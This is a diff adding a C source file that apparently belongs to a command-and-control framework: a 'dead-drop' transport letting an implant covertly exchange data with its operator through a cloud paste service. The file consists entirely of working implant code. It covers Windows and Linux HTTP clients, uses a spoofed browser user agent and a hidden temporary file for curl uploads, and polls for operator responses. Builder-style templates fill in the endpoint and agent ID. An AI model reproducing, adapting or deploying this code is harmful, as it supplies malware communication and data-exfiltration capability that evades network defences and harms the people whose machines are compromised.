@@ -1,0 +1,260 @@
+#include "transport_deaddrop.h"
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+
+/* Dead-drop transport: uses a cloud paste service as an intermediary.
+   Implant uploads data as a paste, server polls and retrieves.
+   Response is polled from a separate paste key. */
+
+#define DD_API_URL  "{{ config.deaddrop_url | default('https://paste.example.com') }}"
+#define DD_API_KEY  "{{ config.deaddrop_key | default('') }}"
+#define DD_AGENT_ID "{{ config.agent_id | default('agent') }}"
+#define DD_POLL_INTERVAL 5
+#define DD_POLL_MAX 12
+
+#ifdef _WIN32
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+
+static char *_dd_http(const char *url, const char *method,
+                       const void *data, int data_len, int *out_len) {
+    /* Parse host and path from URL */
+    const char *p = url;
+    int use_tls = 0;
+    if (strncmp(p, "https://", 8) == 0) { p += 8; use_tls = 1; }
+    else if (strncmp(p, "http://", 7) == 0) { p += 7; }
+
+    char host[256];
+    char path[512];
+    const char *slash = strchr(p, '/');
+    if (slash) {
+        int hlen = (int)(slash - p);
+        if (hlen > 255) hlen = 255;
+        memcpy(host, p, hlen); host[hlen] = '\0';
+        strncpy(path, slash, sizeof(path) - 1); path[sizeof(path)-1] = '\0';
+    } else {
+        strncpy(host, p, sizeof(host) - 1); host[sizeof(host)-1] = '\0';
+        strcpy(path, "/");
+    }
+
+    wchar_t whost[256], wpath[512];
+    MultiByteToWideChar(CP_UTF8, 0, host, -1, whost, 256);
+    MultiByteToWideChar(CP_UTF8, 0, path, -1, wpath, 512);
+
+    wchar_t wmethod[16];
+    MultiByteToWideChar(CP_UTF8, 0, method, -1, wmethod, 16);
+
+    HINTERNET ses = WinHttpOpen(L"M/1.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                                WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!ses) return NULL;
+
+    int port = use_tls ? INTERNET_DEFAULT_HTTPS_PORT : INTERNET_DEFAULT_HTTP_PORT;
+    HINTERNET con = WinHttpConnect(ses, whost, port, 0);
+    if (!con) { WinHttpCloseHandle(ses); return NULL; }
+
+    DWORD flags = use_tls ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET req = WinHttpOpenRequest(con, wmethod, wpath, NULL,
+                                        WINHTTP_NO_REFERER,
+                                        WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    if (!req) { WinHttpCloseHandle(con); WinHttpCloseHandle(ses); return NULL; }
+
+    if (DD_API_KEY[0]) {
+        wchar_t auth_hdr[512];
+        char hdr_str[512];
+        snprintf(hdr_str, sizeof(hdr_str), "X-Api-Key: %s", DD_API_KEY);
+        MultiByteToWideChar(CP_UTF8, 0, hdr_str, -1, auth_hdr, 512);
+        WinHttpAddRequestHeaders(req, auth_hdr, -1, WINHTTP_ADDREQ_FLAG_ADD);
+    }
+
+    BOOL ok = WinHttpSendRequest(req, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                                  (LPVOID)data, data_len, data_len, 0);
+    if (!ok || !WinHttpReceiveResponse(req, NULL)) {
+        WinHttpCloseHandle(req); WinHttpCloseHandle(con); WinHttpCloseHandle(ses);
+        return NULL;
+    }
+
+    char *result = NULL;
+    int rlen = 0;
+    DWORD avail, rd;
+    while (WinHttpQueryDataAvailable(req, &avail) && avail > 0) {
+        result = (char *)realloc(result, rlen + avail + 1);
+        WinHttpReadData(req, result + rlen, avail, &rd);
+        rlen += rd;
+    }
+    if (result) result[rlen] = '\0';
+
+    WinHttpCloseHandle(req);
+    WinHttpCloseHandle(con);
+    WinHttpCloseHandle(ses);
+
+    if (out_len) *out_len = rlen;
+    return result;
+}
+
+#else /* Linux */
+
+#include <unistd.h>
+#include <sys/socket.h>
+#include <sys/time.h>
+#include <netdb.h>
+
+/* Parse host, port, path from a URL. Returns 1 on success. */
+static int _dd_parse_url(const char *url, char *host, int hsz, int *port, char *path, int psz) {
+    int https = 0;
+    const char *p = url;
+    if (strncmp(p, "https://", 8) == 0) { https = 1; p += 8; }
+    else if (strncmp(p, "http://", 7) == 0) { p += 7; }
+    else return 0;
+    *port = https ? 443 : 80;
+    const char *sl = strchr(p, '/');
+    const char *co = strchr(p, ':');
+    int hlen;
+    if (co && (!sl || co < sl)) { hlen=(int)(co-p); *port=atoi(co+1); }
+    else if (sl) { hlen=(int)(sl-p); }
+    else { hlen=(int)strlen(p); }
+    if (hlen >= hsz) hlen = hsz-1;
+    memcpy(host, p, hlen); host[hlen]='\0';
+    strncpy(path, sl ? sl : "/", psz-1); path[psz-1]='\0';
+    return !https; /* only plain HTTP supported; return 0 for HTTPS → curl fallback */
+}
+
+static char *_dd_native(const char *host, int port, const char *method,
+                         const char *path, const char *api_key,
+                         const void *data, int data_len, int *out_len) {
+    if (out_len) *out_len = 0;
+    struct addrinfo hints={0}, *res=NULL;
+    hints.ai_family=AF_UNSPEC; hints.ai_socktype=SOCK_STREAM;
+    char ps[8]; snprintf(ps,sizeof(ps),"%d",port);
+    if (getaddrinfo(host,ps,&hints,&res)!=0||!res) return NULL;
+    int s=socket(res->ai_family,SOCK_STREAM,res->ai_protocol);
+    if (s>=0){
+        struct timeval tv={30,0};
+        setsockopt(s,SOL_SOCKET,SO_RCVTIMEO,&tv,sizeof(tv));
+        setsockopt(s,SOL_SOCKET,SO_SNDTIMEO,&tv,sizeof(tv));
+        if(connect(s,res->ai_addr,res->ai_addrlen)!=0){close(s);s=-1;}
+    }
+    freeaddrinfo(res);
+    if (s<0) return NULL;
+
+    char hdr[2048]; int hp=0;
+    hp+=snprintf(hdr+hp,sizeof(hdr)-hp,
+        "%s %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\nUser-Agent: Mozilla/5.0\r\n",
+        method, path, host);
+    if (api_key && api_key[0])
+        hp+=snprintf(hdr+hp,sizeof(hdr)-hp,"X-Api-Key: %s\r\n",api_key);
+    if (data && data_len>0)
+        hp+=snprintf(hdr+hp,sizeof(hdr)-hp,"Content-Length: %d\r\n",data_len);
+    hp+=snprintf(hdr+hp,sizeof(hdr)-hp,"\r\n");
+    send(s,hdr,hp,0);
+    if (data&&data_len>0) {
+        const char *bp=(const char*)data; int sent=0;
+        while(sent<data_len){int n=(int)send(s,bp+sent,data_len-sent,0);if(n<=0)break;sent+=n;}
+    }
+
+    int cap=16384,rlen=0; char *rbuf=(char*)malloc(cap);
+    if(!rbuf){close(s);return NULL;}
+    while(1){
+        if(rlen+4096>=cap){char *nb=(char*)realloc(rbuf,cap*2);if(!nb)break;rbuf=nb;cap*=2;}
+        int n=(int)recv(s,rbuf+rlen,cap-rlen-1,0);if(n<=0)break;rlen+=n;
+    }
+    close(s);
+    if(!rlen){free(rbuf);return NULL;}
+    rbuf[rlen]='\0';
+    char *split=strstr(rbuf,"\r\n\r\n");
+    if(!split){free(rbuf);return NULL;}
+    split+=4; int blen=(int)(rbuf+rlen-split);
+    char *result=(char*)malloc(blen+1);
+    if(!result){free(rbuf);return NULL;}
+    memcpy(result,split,blen); result[blen]='\0';
+    free(rbuf);
+    if(out_len)*out_len=blen;
+    return result;
+}
+
+static char *_dd_http(const char *url, const char *method,
+                       const void *data, int data_len, int *out_len) {
+    char host[256], path[512]; int port;
+    if (_dd_parse_url(url, host, sizeof(host), &port, path, sizeof(path))) {
+        /* Plain HTTP — use native socket (zero deps) */
+        return _dd_native(host, port, method, path, DD_API_KEY[0] ? DD_API_KEY : NULL,
+                          data, data_len, out_len);
+    }
+    /* HTTPS — fall back to curl */
+    char cmd[2048];
+    char tmpfile[256];
+    snprintf(tmpfile, sizeof(tmpfile), "/tmp/.dd_%d", getpid());
+    if (data && data_len > 0) {
+        FILE *f = fopen(tmpfile, "wb"); if (!f) return NULL;
+        fwrite(data, 1, data_len, f); fclose(f);
+        if (DD_API_KEY[0])
+            snprintf(cmd,sizeof(cmd),"curl -s -X %s -H 'X-Api-Key: %s' --data-binary @%s '%s' 2>/dev/null",
+                     method, DD_API_KEY, tmpfile, url);
+        else
+            snprintf(cmd,sizeof(cmd),"curl -s -X %s --data-binary @%s '%s' 2>/dev/null",method,tmpfile,url);
+    } else {
+        if (DD_API_KEY[0])
+            snprintf(cmd,sizeof(cmd),"curl -s -X %s -H 'X-Api-Key: %s' '%s' 2>/dev/null",method,DD_API_KEY,url);
+        else
+            snprintf(cmd,sizeof(cmd),"curl -s -X %s '%s' 2>/dev/null",method,url);
+    }
+    FILE *p=popen(cmd,"r"); if(!p){unlink(tmpfile);return NULL;}
+    char *result=NULL; int rlen=0; char buf[4096]; int got;
+    while((got=(int)fread(buf,1,sizeof(buf),p))>0){
+        result=(char*)realloc(result,rlen+got+1);
+        memcpy(result+rlen,buf,got); rlen+=got;
+    }
+    pclose(p); unlink(tmpfile);
+    if(result)result[rlen]='\0';
+    if(out_len)*out_len=rlen;
+    return result;
+}
+
+#endif
+
+static char *dd_request(const char *path, const char *hdrs,
+                          const void *body, int body_len, int *resp_len) {
+    /* Upload: POST data to DD_API_URL/upload/<agent_id>/<nonce> */
+    char url[1024];
+    unsigned int nonce = (unsigned int)rand();
+    snprintf(url, sizeof(url), "%s/upload/%s/%08x", DD_API_URL, DD_AGENT_ID, nonce);
+
+    /* Pack: path\nhdrs\nbody */
+    int meta_len = (int)strlen(path) + 1 + (hdrs ? (int)strlen(hdrs) : 0) + 1;
+    int total = meta_len + body_len;
+    unsigned char *pkt = (unsigned char *)calloc(1, total);
+    int pos = 0;
+    memcpy(pkt + pos, path, strlen(path)); pos += (int)strlen(path);
+    pkt[pos++] = '\n';
+    if (hdrs) { memcpy(pkt + pos, hdrs, strlen(hdrs)); pos += (int)strlen(hdrs); }
+    pkt[pos++] = '\n';
+    if (body && body_len > 0) memcpy(pkt + pos, body, body_len);
+
+    int up_len = 0;
+    char *up_resp = _dd_http(url, "POST", pkt, total, &up_len);
+    free(pkt);
+    free(up_resp);
+
+    /* Poll for response at DD_API_URL/poll/<agent_id>/<nonce> */
+    snprintf(url, sizeof(url), "%s/poll/%s/%08x", DD_API_URL, DD_AGENT_ID, nonce);
+
+    for (int i = 0; i < DD_POLL_MAX; i++) {
+#ifdef _WIN32
+        Sleep(DD_POLL_INTERVAL * 1000);
+#else
+        sleep(DD_POLL_INTERVAL);
+#endif
+        int rlen = 0;
+        char *resp = _dd_http(url, "GET", NULL, 0, &rlen);
+        if (resp && rlen > 0) {
+            if (resp_len) *resp_len = rlen;
+            return resp;
+        }
+        free(resp);
+    }
+
+    return NULL;
+}
+
+const transport_t tr_deaddrop = { "deaddrop", dd_request };
